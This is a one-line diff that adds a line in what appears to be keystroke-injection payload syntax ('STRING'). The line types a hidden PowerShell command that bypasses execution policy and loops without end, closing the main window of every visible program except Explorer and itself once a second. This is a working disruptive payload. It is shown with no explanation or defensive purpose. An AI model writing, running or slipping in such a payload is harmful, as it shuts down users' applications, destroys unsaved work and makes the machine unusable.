@@ -1,0 +1,1 @@
+STRING powershell -w h -NoP -NonI -Exec Bypass while(1) {$ws=gps|?{$_.MainWindowHandle-ne 0};foreach($w in $ws){if($w.ProcessName-ne'explorer'-and$w.Id-ne$PID){$w.CloseMainWindow()}}sleep -Seconds 1}
